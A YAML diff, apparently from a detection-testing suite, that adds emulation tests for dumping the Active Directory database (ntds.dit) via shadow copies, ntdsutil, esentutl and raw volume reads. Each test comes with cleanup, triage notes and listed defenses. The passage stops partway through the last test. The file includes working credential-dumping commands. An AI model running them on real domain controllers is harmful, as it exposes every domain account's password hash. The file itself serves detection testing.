@@ -1,0 +1,717 @@
+attack_technique: T1003.003
+display_name: 'OS Credential Dumping: NTDS'
+tactics:
+  - credential-access
+description: |
+  Adversaries copy ntds.dit, the Active Directory database on domain controllers, together with the SYSTEM hive whose boot key decrypts it, to extract every domain account's password hash offline. Because the database is locked while AD runs, they go through shadow copies (vssadmin, WMI, diskshadow, esentutl /vss), ntdsutil's install-from-media copies, or raw reads of the volume.
+
+  These tests run only on domain controllers. Every copy of ntds.dit goes to a folder only administrators can read and is deleted in cleanup, and every shadow copy a test creates is deleted by its ID.
+defenses:
+  - Alerting on shadow copy creation and ntdsutil or esentutl use on domain controllers outside the backup system.
+  - Limiting interactive and remote administrative access to domain controllers to a small tier-0 group.
+  - Monitoring raw volume access on domain controllers.
+tests:
+  - id: 46bbd6f8-d9d7-4e5f-a23d-6722b12008e9
+    name: Shadow copy of the system drive created with vssadmin (domain controller)
+    description: Creates a volume shadow copy of the drive holding ntds.dit with vssadmin create shadow, the usual
+      first step to copy the locked AD database.
+    source:
+      type: art
+      art_guid: dcebead7-6c28-4b4b-bf3c-79deb1b1fc7f
+      art_name: Create Volume Shadow Copy with vssadmin
+      changes: The ID of the shadow copy the test creates is recorded and only that copy is deleted in cleanup, which
+        is verified (ART leaves it); skipped unless the host is a domain controller; success checks vssadmin returned
+        a shadow copy ID.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      drive_letter:
+        description: Drive to copy.
+        type: string
+        default: 'C:'
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $out = vssadmin.exe create shadow /for=#{drive_letter} | Out-String
+        Write-Output $out
+        $id = [regex]::Match($out, "Shadow Copy ID: (\{[0-9a-fA-F-]+\})").Groups[1].Value
+        if (-not $id) { exit 1 }
+        Set-Content "$env:TEMP\simtest-T1003.003-vssadmin.shadow" $id
+        exit 0
+    success_criteria: vssadmin creates a shadow copy and returns its ID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1003.003-vssadmin.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-vssadmin.shadow").Trim()
+          Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-vssadmin.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-vssadmin.shadow").Trim()
+        if (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-vssadmin.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 6e6d29c3-53a1-4caa-9bd6-4fc34cb8fb4b
+    name: ntds.dit and the SYSTEM hive copied out of a shadow copy (domain controller)
+    description: Makes a shadow copy, copies ntds.dit and the SYSTEM hive out of it, and saves the live SYSTEM hive
+      with reg save; the AD password hashes can then be extracted offline.
+    source:
+      type: art
+      art_guid: c6237146-9ea6-4711-85c9-c56d263a6b03
+      art_name: Copy NTDS.dit from Volume Shadow Copy
+      changes: The test makes its own shadow copy and reads it through the device path WMI reports (ART assumes HarddiskVolumeShadowCopy1
+        exists); the copies go to a folder only administrators can read and are deleted with the shadow copy in cleanup,
+        which is verified (the copies hold every domain password hash); success checks both files were copied.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $d = "C:\Windows\Temp\simtest-ntds"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        icacls $d /inheritance:r /grant:r "BUILTIN\Administrators:(OI)(CI)F" "NT AUTHORITY\SYSTEM:(OI)(CI)F" | Out-Null
+        $r = Invoke-CimMethod -ClassName Win32_ShadowCopy -MethodName Create -Arguments @{ Volume = 'C:\'; Context = 'ClientAccessible' }
+        if ($r.ReturnValue -ne 0) { exit 1 }
+        Set-Content "$env:TEMP\simtest-T1003.003-copy.shadow" $r.ShadowID
+        $vsc = (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $r.ShadowID }).DeviceObject
+        cmd.exe /c "copy `"$vsc\Windows\NTDS\NTDS.dit`" `"$d\ntds.dit`""
+        cmd.exe /c "copy `"$vsc\Windows\System32\config\SYSTEM`" `"$d\VSC_SYSTEM_HIVE`""
+        reg save HKLM\SYSTEM "$d\SYSTEM_HIVE" /y | Out-Null
+        if (-not ((Test-Path "$d\ntds.dit") -and (Test-Path "$d\VSC_SYSTEM_HIVE"))) { exit 1 }
+        exit 0
+    success_criteria: ntds.dit and the SYSTEM hive are copied out of the shadow copy.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-ntds" -Recurse -Force -ErrorAction SilentlyContinue
+        if (Test-Path "$env:TEMP\simtest-T1003.003-copy.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-copy.shadow").Trim()
+          Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (Test-Path "C:\Windows\Temp\simtest-ntds") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-copy.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-copy.shadow").Trim()
+        if (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-copy.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 84dc0f79-1b9e-4408-9ac9-b79a1a204675
+    name: Active Directory database copied with ntdsutil IFM (domain controller)
+    description: Uses ntdsutil's install-from-media feature (ac i ntds, ifm, create full) to write a consistent copy
+      of ntds.dit and the registry hives.
+    source:
+      type: art
+      art_guid: 2364e33d-ceab-4641-8468-bfb1d7cc2723
+      art_name: Dump Active Directory Database with NTDSUtil
+      changes: The output folder is restricted to administrators and removed in cleanup, which is verified; success
+        checks ntds.dit was written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $o = "C:\Windows\Temp\simtest-ntds-ifm"
+        Remove-Item $o -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $o -Force | Out-Null
+        icacls $o /inheritance:r /grant:r "BUILTIN\Administrators:(OI)(CI)F" "NT AUTHORITY\SYSTEM:(OI)(CI)F" | Out-Null
+        ntdsutil "ac i ntds" "ifm" "create full $o" q q
+        if (-not (Test-Path "$o\Active Directory\ntds.dit")) { exit 1 }
+        exit 0
+    success_criteria: ntdsutil writes ntds.dit and the hives to the output folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "C:\Windows\Temp\simtest-ntds-ifm" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "C:\Windows\Temp\simtest-ntds-ifm")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 68e0a8a9-181b-4fda-aa58-022860832c5f
+    name: Shadow copy created with wmic shadowcopy call create (domain controller)
+    description: Creates a shadow copy through WMI with wmic shadowcopy call create.
+    source:
+      type: art
+      art_guid: 224f7de0-8f0a-4a94-b5d8-989b036c86da
+      art_name: Create Volume Shadow Copy with WMI
+      changes: The ID of the shadow copy the test creates is recorded and only that copy is deleted in cleanup, which
+        is verified (ART leaves it); skipped unless the host is a domain controller; skipped where wmic.exe is missing;
+        success checks WMI returned a shadow copy ID.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      drive_letter:
+        description: Volume to copy.
+        type: string
+        default: C:\
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+      - check: if (Test-Path "$env:SystemRoot\System32\wbem\wmic.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: wmic.exe is present
+    execute:
+      shell: powershell
+      command: |
+        $out = wmic shadowcopy call create Volume='#{drive_letter}' | Out-String
+        Write-Output $out
+        $id = [regex]::Match($out, 'ShadowID = "(\{[0-9a-fA-F-]+\})"').Groups[1].Value
+        if (-not $id) { exit 1 }
+        Set-Content "$env:TEMP\simtest-T1003.003-wmic.shadow" $id
+        exit 0
+    success_criteria: WMI creates a shadow copy and returns its ID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1003.003-wmic.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-wmic.shadow").Trim()
+          Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-wmic.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-wmic.shadow").Trim()
+        if (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-wmic.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 40a79bfb-aa50-4b12-b429-13d2157dfa97
+    name: Shadow copy created on a domain controller remotely with wmic /node
+    description: Creates a shadow copy on a domain controller from another machine through WMI with wmic /node.
+    source:
+      type: art
+      art_guid: d893459f-71f0-484d-9808-ec83b2b64226
+      art_name: Create Volume Shadow Copy remotely with WMI
+      changes: The shadow copy's ID is recorded and only that copy is deleted on the target in cleanup, which is verified
+        (ART leaves it); success checks WMI returned an ID.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      drive_letter:
+        description: Volume to copy.
+        type: string
+        default: C:\
+      target_host:
+        description: Domain controller.
+        type: string
+        default: localhost
+    dependencies:
+      - check: |
+          wmic /node:"#{target_host}" shadowcopy list brief >nul 2>&1 && exit /b 0
+          wmic /node:"#{target_host}" os get caption >nul 2>&1 || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: The target answers WMI and you are an administrator on it
+    execute:
+      shell: powershell
+      command: |
+        $out = wmic /node:"#{target_host}" shadowcopy call create Volume='#{drive_letter}' | Out-String
+        Write-Output $out
+        $id = [regex]::Match($out, 'ShadowID = "(\{[0-9a-fA-F-]+\})"').Groups[1].Value
+        if (-not $id) { exit 1 }
+        Set-Content "$env:TEMP\simtest-T1003.003-remote.shadow" $id
+        exit 0
+    success_criteria: WMI on the target creates a shadow copy and returns its ID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1003.003-remote.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-remote.shadow").Trim()
+          Get-CimInstance -ComputerName "#{target_host}" Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-remote.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-remote.shadow").Trim()
+        if (Get-CimInstance -ComputerName "#{target_host}" Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-remote.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. Remote WMI (DCOM) to a domain controller from a workstation.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 88e10626-ba03-4e2d-985c-efb698732330
+    name: ntds.dit copied through a shadow copy with esentutl /vss, started remotely by WMI
+    description: Starts esentutl.exe /y /vss on a domain controller through WMI, which copies the locked ntds.dit
+      through a temporary shadow copy in one step.
+    source:
+      type: art
+      art_guid: 21c7bf80-3e8b-40fa-8f9d-f5b194ff2865
+      art_name: Create Volume Shadow Copy remotely (WMI) with esentutl
+      changes: 'The copy goes to C:\Windows\Temp on the target instead of the root of C: and is deleted in cleanup,
+        which is verified (ART leaves c:\ntds.dit behind); success waits for the copy to appear, because WMI starts
+        the process and returns immediately.'
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      source_path:
+        description: File to copy.
+        type: string
+        default: c:\windows\ntds\ntds.dit
+      target_host:
+        description: Domain controller.
+        type: string
+        default: localhost
+    dependencies:
+      - check: |
+          wmic /node:"#{target_host}" os get caption >nul 2>&1 || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: The target answers WMI and you are an administrator on it
+    execute:
+      shell: powershell
+      command: |
+        $out = wmic /node:"#{target_host}" process call create "cmd.exe /c esentutl.exe /y /vss #{source_path} /d C:\Windows\Temp\simtest-ntds-esentutl.dit" | Out-String
+        Write-Output $out
+        if ($out -notmatch 'ReturnValue = 0') { exit 1 }
+        $h = "#{target_host}"; if ($h -eq 'localhost') { $h = $env:COMPUTERNAME }
+        $remote = "\\$h\C$\Windows\Temp\simtest-ntds-esentutl.dit"
+        for ($i = 0; $i -lt 120 -and -not (Test-Path $remote); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path $remote)) { exit 1 }
+        exit 0
+      timeout_seconds: 600
+    success_criteria: esentutl writes a copy of ntds.dit on the target.
+    cleanup:
+      shell: powershell
+      command: |
+        $h = "#{target_host}"; if ($h -eq "localhost") { $h = $env:COMPUTERNAME }
+        Start-Sleep -Seconds 5
+        Remove-Item "\\$h\C$\Windows\Temp\simtest-ntds-esentutl.dit" -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $h = "#{target_host}"; if ($h -eq "localhost") { $h = $env:COMPUTERNAME }
+        if (Test-Path "\\$h\C$\Windows\Temp\simtest-ntds-esentutl.dit") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. esentutl.exe /y /vss with ntds.dit as the source.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 9f295204-a152-4738-92d5-c15eff5b1740
+    name: Shadow copy created through Win32_ShadowCopy in PowerShell (domain controller)
+    description: Creates a shadow copy by calling Win32_ShadowCopy.Create from PowerShell.
+    source:
+      type: art
+      art_guid: 542bb97e-da53-436b-8e43-e0a7d31a6c24
+      art_name: Create Volume Shadow Copy with Powershell
+      changes: The ID of the shadow copy the test creates is recorded and only that copy is deleted in cleanup, which
+        is verified (ART leaves it); skipped unless the host is a domain controller; cleanup is verified; success
+        checks a shadow copy ID came back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      drive_letter:
+        description: Volume to copy.
+        type: string
+        default: C:\
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $r = (Get-WmiObject -List Win32_ShadowCopy).Create('#{drive_letter}', 'ClientAccessible')
+        $Shadow_Id = $r.ShadowId
+        if (-not $Shadow_Id) { exit 1 }
+        Set-Content -Path "$env:TEMP\simtest-T1003.003-ps.shadow" -Value "$Shadow_Id"
+        exit 0
+    success_criteria: Win32_ShadowCopy.Create returns a shadow copy ID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1003.003-ps.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-ps.shadow").Trim()
+          Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-ps.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-ps.shadow").Trim()
+        if (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-ps.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: eab27172-8556-4920-b8ab-22543619e084
+    name: Shadow copy created and linked into the file system with mklink
+    description: Creates a shadow copy with vssadmin and links it into the file system with mklink /D, so its files
+      (including ntds.dit) can be browsed and copied like a folder.
+    source:
+      type: art
+      art_guid: 21748c28-2793-4284-9e07-d6d028b66702
+      art_name: Create Symlink to Volume Shadow Copy
+      changes: The link points at the shadow copy vssadmin actually created (ART assumes HarddiskVolumeShadowCopy1);
+        skipped if the link path already exists; cleanup removes only the link (rmdir without /s, so nothing inside
+        is touched) and the shadow copy, and is verified; success checks the link resolves.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      drive_letter:
+        description: Drive to copy.
+        type: string
+        default: 'C:'
+      symlink_path:
+        description: Where to create the link.
+        type: string
+        default: C:\Temp\simtest-vssstore
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+      - check: if (Test-Path "#{symlink_path}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Nothing exists at the link path yet
+    execute:
+      shell: powershell
+      command: |
+        $out = vssadmin.exe create shadow /for=#{drive_letter} | Out-String
+        Write-Output $out
+        $id = [regex]::Match($out, "Shadow Copy ID: (\{[0-9a-fA-F-]+\})").Groups[1].Value
+        if (-not $id) { exit 1 }
+        Set-Content "$env:TEMP\simtest-T1003.003-link.shadow" $id
+        $vol = [regex]::Match($out, "Shadow Copy Volume Name: (\S+)").Groups[1].Value
+        New-Item -ItemType Directory (Split-Path "#{symlink_path}") -Force | Out-Null
+        cmd.exe /c "mklink /D `"#{symlink_path}`" $vol\"
+        if (-not (Test-Path "#{symlink_path}\Windows")) { exit 1 }
+        exit 0
+    success_criteria: The link opens the shadow copy's files.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "#{symlink_path}") { cmd.exe /c "rmdir `"#{symlink_path}`"" }
+        if (Test-Path "$env:TEMP\simtest-T1003.003-link.shadow") { $id = (Get-Content "$env:TEMP\simtest-T1003.003-link.shadow").Trim()
+          Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id } | Remove-CimInstance -ErrorAction SilentlyContinue }
+      verify: |
+        if (Test-Path "#{symlink_path}") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1003.003-link.shadow")) { exit 0 }
+        $id = (Get-Content "$env:TEMP\simtest-T1003.003-link.shadow").Trim()
+        if (Get-CimInstance Win32_ShadowCopy | Where-Object { $_.ID -eq $id }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1003.003-link.shadow" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. mklink /D to \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy paths.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 6c33324e-54bc-4fdc-a1d0-110a33ca3919
+    name: Persistent shadow copy exposed as a drive with a diskshadow script
+    description: 'Runs a diskshadow script that makes a persistent shadow copy of C: and exposes it as drive S:, so
+      ntds.dit can be copied from S:\Windows\NTDS.'
+    source:
+      type: art
+      art_guid: b385996c-0e7d-4e27-95a4-aca046b119a7
+      art_name: Create Volume Shadow Copy with diskshadow
+      changes: 'ART''s script is written by the test with its metadata file in the test''s own folder (ART writes
+        to c:\exfil); skipped if S: is in use; cleanup removes the exposed drive and the shadow copy with diskshadow
+        and is verified (ART leaves a persistent shadow copy mounted as S:); success checks S: shows the copy.'
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+      - check: if ((Test-Path "S:\") -or -not (Test-Path "$env:SystemRoot\System32\diskshadow.exe")) { exit 1 } else
+          { exit 0 }
+        shell: powershell
+        description: 'diskshadow.exe is present and drive letter S: is free'
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1003.003-diskshadow"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        @("set context persistent nowriters", "set metadata $d\metadata.cab", "add volume c: alias loot", "create", "expose %loot% s:") | Set-Content "$d\diskshadow.txt" -Encoding ascii
+        diskshadow.exe /s "$d\diskshadow.txt"
+        if (-not (Test-Path "S:\Windows")) { exit 1 }
+        exit 0
+    success_criteria: 'diskshadow creates the shadow copy and S: shows its contents.'
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "S:\Windows") { "delete shadows exposed s:" | diskshadow.exe | Out-Null }
+        Remove-Item "$env:TEMP\simtest-T1003.003-diskshadow" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "S:\Windows") -or (Test-Path "$env:TEMP\simtest-T1003.003-diskshadow")) { exit 1 } else
+        { exit 0 }
+    analyst_notes:
+      triage: 'Shadow copy creation on domain controllers (vssadmin create shadow, Win32_ShadowCopy.Create, diskshadow),
+        ntdsutil ''ifm'' ''create full'', esentutl /y /vss, copies of ntds.dit or the SYSTEM hive (Sysmon 11), raw
+        volume reads of \\.\C: by PowerShell, and VSS events 8222 and 8224; ESENT events 216, 325 and 326 when ntdsutil
+        makes an install-from-media copy. diskshadow.exe run with /s and a script, and a new drive letter backed by
+        a shadow copy.'
+      false_positives: Backup software creates shadow copies on domain controllers; copies of ntds.dit outside backups
+        and AD tooling are never normal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.003/T1003.003.yaml
+
+  - id: 49fcfbcd-72f7-4641-abef-5818e3371b67
+    name: ntds.dit copied by parsing the MFT from the raw volume (UnderlayCopy)
+    description: Copies ntds.dit and the SYSTEM hive by reading the raw volume and parsing the NTFS master file table,
+      bypassing the file locks without a shadow copy.
+    source:
+      type: art
+      art_guid: f57cb283-c131-4e2f-8a6c-363d575748b2
+      art_name: Copy NTDS in low level NTFS acquisition via MFT parsing
+      changes: UnderlayCopy.ps1 comes from the hash-pinned manifest at the commit ART uses (ART downloads it at run
+        time); the copies go to a folder only administrators can read and are deleted in cleanup, which is verified;
+        success checks both files were written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: underlaycopy
+      - check: |
+          reg query HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\ProductOptions /v ProductType | findstr LanmanNT >nul || exit /b 1
+          exit /b 0
+        shell: cmd
+        description: This host is a domain controller
+    execute:
+      shell: powershell
+      command: |
+        $d = "C:\Windows\Temp\simtest-ntds-underlay"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        icacls $d /inheritance:r /grant:r "BUILTIN\Administrators:(OI)(CI)F" "NT AUTHORITY\SYSTEM:(OI)(CI)F" | Out-Null
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:underlaycopy}")
